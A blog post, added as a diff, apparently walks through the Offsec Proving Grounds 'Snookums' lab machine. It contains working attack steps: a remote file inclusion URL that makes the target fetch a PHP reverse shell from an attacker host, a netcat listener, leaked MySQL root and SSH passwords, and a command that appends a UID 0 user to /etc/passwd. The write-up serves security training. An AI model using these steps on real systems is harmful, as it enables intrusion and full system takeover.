@@ -1,0 +1,193 @@
+---
+layout: post
+title: "Offsec Proving Grounds - Snookums Walkthrough"
+subtitle: "Intermediate Difficulty"
+date: 2025-11-23
+author: "May Azcarraga"
+categories: [security, penetration-testing]
+tags: [offsec, proving-grounds, linux, rfi, ssh, mysql]
+img: ":2025-11-23-snookums/Pasted-image-20251123165741.png"
+image_viewer_on: true
+image_lazy_loader_on: true
+---
+
+# Snookums — Proving Grounds
+
+**IP:** 192.168.126.58
+**OS:** CentOS Linux
+**Stack:** Apache 2.4.6 / Simple PHP Photo Gallery 0.8 / MySQL 8.0.20
+**Vulnerability chain:** EDB-48424 RFI → PHP reverse shell as `apache` → `db.php` MySQL root credentials → `SimplePHPGal` database → double-base64 decoded user passwords → `michael:HockSydneyCertify123` SSH → `michael` owns `/etc/passwd` → append root user → SSH as `GitRekt` → root
+
+---
+
+## 1. Overview
+
+Snookums runs Simple PHP Photo Gallery 0.8, which has a known remote file inclusion vulnerability. The exploit fetches an attacker-hosted PHP reverse shell through the `image.php?img=` parameter, landing a shell as the `apache` service account. The web root contains `db.php` with hardcoded MySQL root credentials. Connecting to MySQL reveals the application's `users` table, where passwords are stored as double-encoded base64. Decoding them yields cleartext passwords, and `michael:HockSydneyCertify123` works for SSH. A check of `/etc/passwd` permissions shows the file is owned by `michael`, allowing direct modification. Adding a crafted entry with UID 0 creates a root-equivalent account accessible via SSH.
+
+---
+
+## 2. Reconnaissance
+
+### 2.1 Port Scan
+
+```bash
+nmap -Pn -O -sV -sS -sC -A 192.168.126.58
+```
+
+| Port | Service | Notes |
+|------|---------|-------|
+| 21 | FTP | vsftpd 3.0.2, anonymous login allowed |
+| 22 | SSH | OpenSSH 7.4 |
+| 80 | HTTP | Apache 2.4.6 (CentOS) PHP/5.4.16 |
+| 111 | rpcbind | |
+| 139/445 | SMB | Samba 4.10.4 |
+| 3306 | MySQL | unauthorized (no external access) |
+
+### 2.2 Web Enumeration
+
+Port 80 displayed the **Simple PHP Photo Gallery** header, and the version `v0.8` was visible in the page source. A Google search for this software returned EDB-48424 — a remote file inclusion vulnerability in `image.php`.
+
+---
+
+## 3. Vulnerability Identification
+
+### EDB-48424 — Simple PHP Photo Gallery RFI
+
+`image.php` passes the `img` GET parameter directly to an include/file function without path sanitisation. An attacker can supply an external URL, causing the server to fetch and execute the remote PHP file.
+
+---
+
+## 4. Exploitation
+
+### Step 1 — Host the reverse shell
+
+```bash
+cp /usr/share/webshells/php/php-reverse-shell.php shell.php
+# Edit $ip and $port
+sudo python3 -m http.server 80
+```
+
+### Step 2 — Start listener and trigger RFI
+
+```bash
+nc -nlvp 445
+```
+
+In a browser: `http://192.168.126.58/image.php?img=http://192.168.45.X/shell.php`
+
+```
+uid=48(apache) gid=48(apache) groups=48(apache)
+```
+
+**Why it works:** The `img` parameter is passed to a PHP file-handling function with no URL or path sanitisation. When an external URL is supplied, PHP fetches the remote file and executes it server-side. The PHP server must have `allow_url_include` enabled — an unsafe configuration common on older CentOS/PHP stacks.
+
+---
+
+## 5. Privilege Escalation
+
+### Step 1 — Recover MySQL credentials from db.php
+
+```bash
+cat /var/www/html/db.php
+```
+
+```php
+define('DBHOST', '127.0.0.1');
+define('DBUSER', 'root');
+define('DBPASS', 'MalapropDoffUtilize1337');
+define('DBNAME', 'SimplePHPGal');
+```
+
+### Step 2 — Dump user credentials and decode
+
+```bash
+python -c 'import pty; pty.spawn("/bin/bash")'
+mysql -u root -p  # MalapropDoffUtilize1337
+```
+
+```sql
+USE SimplePHPGal;
+SELECT * FROM users;
+```
+
+```
+| josh    | VFc5aWFXeHBlbVZIYVhOelUyVmxaSFJwYldVM05EYz0= |
+| michael | U0c5amExTjVaRzVsZVVObGNuUnBabmt4TWpNPQ==     |
+| serena  | VDNabGNtRnNiRU55WlhOMFRHVmhiakF3TUE5PQ==     |
+```
+
+The passwords are double-encoded base64. I decoded them in CyberChef using two sequential "From Base64" operations:
+
+```
+michael → U0c5amExTjVaRzVsZVVObGNuUnBabmt4TWpNPQ== → HockSydneyCertify123
+```
+
+### Step 3 — SSH as michael
+
+```bash
+ssh michael@192.168.126.58
+# Password: HockSydneyCertify123
+```
+
+```
+uid=1000(michael) gid=1000(michael) groups=1000(michael)
+```
+
+### Step 4 — /etc/passwd owned by michael → add root user
+
+```bash
+ls -lah /etc/passwd
+# -rw-r--r--. 1 michael root 1.2K Jun 9 10:22 /etc/passwd
+
+pw=$(openssl passwd -1 Password123)
+echo "r0ot:${pw}:0:0:root:/root:/bin/bash" >> /etc/passwd
+su r0ot  # Password123
+```
+
+```
+[root@snookums michael]# whoami
+root
+[root@snookums michael]# cat /root/proof.txt
+a231577258327a834451295be4462e80
+```
+
+**Why it works:** The `/etc/passwd` ownership misconfiguration gives `michael` write access to the system's user database. Adding an entry with UID 0 creates a new root-equivalent user. The format — `username:password_hash:0:0::homedir:shell` — is standard; any entry with UID 0 has full root access. `su` accepts the new credential because the password hash generated by `openssl passwd -1` is a valid MD5-crypt hash that the system's PAM stack can verify.
+
+---
+
+## 6. Proof
+
+```bash
+hostname && whoami && cat /root/proof.txt && ip a
+```
+
+```
+snookums
+root
+a231577258327a834451295be4462e80
+
+inet 192.168.126.58/24
+```
+
+**local.txt:** not captured (apache user — no access to /home/)
+
+---
+
+## 7. What I Learned
+
+**What worked:**
+- Checking the page title/source for version information before launching any scanner — the version was visible immediately on page load
+- Using MySQL's `FROM_BASE64()` directly in a SELECT rather than decoding manually — one query reveals everything
+- Recognising the double-encoding pattern: when a decoded string still looks like base64, decode it again before concluding it's not useful
+- Checking `/etc/passwd` ownership with `ls -lah` — standard enumeration scripts often miss subtle ownership misconfigurations
+
+**Key takeaway:**
+Web applications that store credentials in config files under the web root (`db.php`, `config.php`) create a reliable pivoting path: RFI/LFI → read config → connect to DB → dump user table → reuse passwords. When password storage is non-standard (base64 instead of a proper hash), always try multiple decode passes before giving up. The `/etc/passwd` ownership bug is a classic — it's unusual enough that it's easy to overlook, but the impact is immediate root.
+
+---
+
+## 8. References
+
+- EDB-48424 — Simple PHP Photo Gallery RFI
+- MySQL `FROM_BASE64()` function for in-database decoding
+- `/etc/passwd` ownership misconfiguration → UID 0 injection
